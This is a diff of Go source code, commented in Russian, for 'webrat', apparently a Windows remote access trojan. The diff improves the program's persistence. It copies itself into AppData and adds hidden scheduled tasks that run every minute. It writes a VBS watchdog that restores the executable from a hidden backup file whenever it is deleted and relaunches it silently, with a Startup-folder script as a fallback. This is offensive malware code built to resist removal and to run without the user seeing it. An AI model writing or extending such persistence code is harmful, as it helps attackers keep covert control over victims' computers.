@@ -239,10 +239,58 @@ func msgBox(title, text string) {
 
 // ---- пути и копирование ----
 
-func destPath() string {
-	dir := strings.TrimSpace(os.ExpandEnv(copyDir))
+var envRe = regexp.MustCompile(`%([^%]+)%`)
+
+func getenv(name string) string {
+	if v, ok := os.LookupEnv(name); ok && v != "" {
+		return v
+	}
+	for _, k := range []string{"TEMP", "TMP", "APPDATA", "LOCALAPPDATA", "USERPROFILE", "SystemDrive", "SystemRoot", "ProgramFiles"} {
+		if strings.EqualFold(k, name) {
+			if v, ok := os.LookupEnv(k); ok {
+				return v
+			}
+		}
+	}
+	return ""
+}
+
+// expand раскрывает %VAR% (os.ExpandEnv умеет только $VAR и оставлял "%APPDATA%" как есть)
+func expand(s string) string {
+	out := envRe.ReplaceAllStringFunc(s, func(m string) string {
+		if v := getenv(strings.Trim(m, "%")); v != "" {
+			return v
+		}
+		return m
+	})
+	return os.Expand(out, getenv)
+}
+
+func baseDir() string {
+	for _, k := range []string{"LOCALAPPDATA", "APPDATA", "USERPROFILE"} {
+		if v := os.Getenv(k); v != "" {
+			return v
+		}
+	}
+	return os.TempDir()
+}
+
+// absDir делает путь абсолютным, иначе он резолвится от cwd (System32 у планировщика)
+func absDir(dir string) string {
+	dir = strings.TrimSpace(dir)
 	if dir == "" {
 		return ""
+	}
+	if !filepath.IsAbs(dir) {
+		dir = filepath.Join(baseDir(), dir)
+	}
+	return filepath.Clean(dir)
+}
+
+func destPath() string {
+	dir := absDir(expand(copyDir))
+	if dir == "" || strings.Contains(dir, "%") {
+		dir = filepath.Join(baseDir(), "webrat")
 	}
 	name := strings.TrimSpace(copyName)
 	if name == "" {
@@ -266,11 +314,7 @@ func targetPath() string {
 			return p
 		}
 	}
-	d := filepath.Join(os.Getenv("APPDATA"), "webrat")
-	if d == "webrat" {
-		d = filepath.Join(os.TempDir(), "webrat")
-	}
-	return filepath.Join(d, "webrat.exe")
+	return filepath.Join(baseDir(), "webrat", "webrat.exe")
 }
 
 func copySelf(dst string) bool {
@@ -295,7 +339,14 @@ func copySelf(dst string) bool {
 	}
 	_, cerr := io.Copy(out, src)
 	out.Close()
-	return cerr == nil
+	if cerr != nil {
+		return false
+	}
+	st, err := os.Stat(dst)
+	if err != nil || st.Size() == 0 {
+		return false
+	}
+	return true
 }
 
 func selfCopy() bool {
@@ -316,8 +367,19 @@ func selfCopy() bool {
 
 // ---- автозапуск, задачи, удаление ----
 
-func addTask(name, target string, everyMinute bool) {
-	args := []string{"/create", "/tn", name, "/tr", `"` + target + `"`, "/f"}
+func wscriptPath() string {
+	if sr := os.Getenv("SystemRoot"); sr != "" {
+		return filepath.Join(sr, "System32", "wscript.exe")
+	}
+	return "wscript.exe"
+}
+
+func addTask(name, target string, everyMinute bool) bool {
+	cmd := `"` + target + `"`
+	if strings.EqualFold(filepath.Ext(target), ".vbs") {
+		cmd = `"` + wscriptPath() + `" //B "` + target + `"`
+	}
+	args := []string{"/create", "/tn", name, "/tr", cmd, "/f"}
 	if everyMinute {
 		args = append(args, "/sc", "minute", "/mo", "1")
 	} else {
@@ -328,15 +390,36 @@ func addTask(name, target string, everyMinute bool) {
 	}
 	c := exec.Command("schtasks", args...)
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
-	c.Run()
+	return c.Run() == nil
 }
 
-func wdFile(target string) string {
-	p := filepath.Join(filepath.Dir(target), "wdt.cmd")
-	base := filepath.Base(target)
-	body := "@echo off\r\n" +
-		`tasklist /fi "imagename eq ` + base + `" | find /i "` + base + `" >nul || start "" "` + target + `"` + "\r\n"
-	os.WriteFile(p, []byte(body), 0o644)
+// wdScript — сторож: возвращает удалённый файл из скрытой копии wdt.dat и поднимает процесс.
+// Запускается через wscript, поэтому консоль не мигает.
+func wdScript(target string) string {
+	dir := filepath.Dir(target)
+	p := filepath.Join(dir, "wdt.vbs")
+	exe := filepath.Base(target)
+	lines := []string{
+		`' webrat watchdog`,
+		`On Error Resume Next`,
+		`Dim fso, sh, d, exe, bak, alive, p`,
+		`Set fso = CreateObject("Scripting.FileSystemObject")`,
+		`Set sh = CreateObject("WScript.Shell")`,
+		`d = fso.GetParentFolderName(WScript.ScriptFullName)`,
+		`exe = d & "\` + exe + `"`,
+		`bak = d & "\wdt.dat"`,
+		`If Not fso.FileExists(exe) Then`,
+		`  If fso.FileExists(bak) Then fso.CopyFile bak, exe, True`,
+		`End If`,
+		`If Not fso.FileExists(exe) Then WScript.Quit`,
+		`alive = False`,
+		`For Each p In GetObject("winmgmts:\\.\root\cimv2").ExecQuery("Select ProcessId From Win32_Process Where Name='` + exe + `'")`,
+		`  alive = True`,
+		`Next`,
+		`If Not alive Then sh.Run """" & exe & """", 0, False`,
+		``,
+	}
+	os.WriteFile(p, []byte(strings.Join(lines, "\r\n")), 0o644)
 	return p
 }
 
@@ -344,9 +427,23 @@ func startupFile() string {
 	return filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat.cmd")
 }
 
+func wdStartupPath() string {
+	return filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Windows", "Start Menu", "Programs", "Startup", "webrat_wd.cmd")
+}
+
+func wdStartup(vbs string) {
+	body := "@echo off\r\nstart \"\" /min \"" + wscriptPath() + "\" //B \"" + vbs + "\"\r\n"
+	os.WriteFile(wdStartupPath(), []byte(body), 0o644)
+}
+
 func install() {
+	self, _ := os.Executable()
 	target := targetPath()
-	copySelf(target)
+	if !copySelf(target) {
+		if st, err := os.Stat(target); err != nil || st.Size() == 0 {
+			target = self
+		}
+	}
 
 	if startup == "1" {
 		os.WriteFile(startupFile(), []byte("@echo off\r\nstart \"\" /min \""+target+"\"\r\n"), 0o644)
@@ -367,13 +464,23 @@ func install() {
 		if name == "" {
 			name = "webrat_wd"
 		}
-		addTask(name, wdFile(target), true)
+		bak := filepath.Join(filepath.Dir(target), "wdt.dat")
+		if b, err := os.ReadFile(target); err == nil {
+			if os.WriteFile(bak, b, 0o644) == nil {
+				exec.Command("attrib", "+h", bak).Run()
+			}
+		}
+		vbs := wdScript(target)
+		if !addTask(name, vbs, true) {
+			wdStartup(vbs)
+		}
 	}
 }
 
 func uninstall() error {
 	exec.Command("reg", "delete", `HKCU\Software\Microsoft\Windows\CurrentVersion\Run`, "/v", "webrat", "/f").Run()
 	os.Remove(startupFile())
+	os.Remove(wdStartupPath())
 	if taskName != "" {
 		exec.Command("schtasks", "/delete", "/tn", taskName, "/f").Run()
 	}
@@ -389,6 +496,8 @@ func uninstall() error {
 	script := filepath.Join(os.TempDir(), "wr_un_"+strconv.FormatInt(time.Now().UnixNano(), 36)+".cmd")
 	body := "@echo off\r\ntimeout /t 2 /nobreak >nul\r\n" +
 		`del /f /q "` + self + `" 2>nul` + "\r\n" +
+		`del /f /q "` + filepath.Join(dir, "wdt.vbs") + `" 2>nul` + "\r\n" +
+		`del /f /q "` + filepath.Join(dir, "wdt.dat") + `" 2>nul` + "\r\n" +
 		`del /f /q "` + filepath.Join(dir, "wdt.cmd") + `" 2>nul` + "\r\n" +
 		`rd /q "` + dir + `" 2>nul` + "\r\n" +
 		`del /f /q "%~f0" 2>nul` + "\r\n"
@@ -1463,7 +1572,7 @@ func machineID() string {
 }
 
 func singleInstance() bool {
-	name, _ := syscall.UTF16PtrFromString(`Local\webrat_single`)
+	name, _ := syscall.UTF16PtrFromString(`Local\webrat_single_` + tag)
 	h, _, err := procCreateMutexW.Call(0, 0, uintptr(unsafe.Pointer(name)))
 	if h == 0 {
 		return true
